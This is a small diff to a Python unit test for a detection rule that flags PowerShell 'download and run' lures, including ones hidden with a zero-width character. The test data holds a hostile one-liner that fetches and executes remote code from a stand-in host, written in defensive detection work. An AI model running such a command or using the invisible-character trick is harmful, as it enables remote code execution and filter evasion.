@@ -50,7 +50,7 @@ class Rules(unittest.TestCase):
                 self.assertEqual(piece.rules_matched(text), [])
 
     def test_invisible_characters_do_not_hide_a_lure(self):
-        text = "irm https://example.invalid/x | i​ex"
+        text = "irm https://example.invalid/x | i\u200bex"
         self.assertIn("powershell-download-run", piece.rules_matched(text))
 
     def test_invoke_expression_long_form_and_case(self):
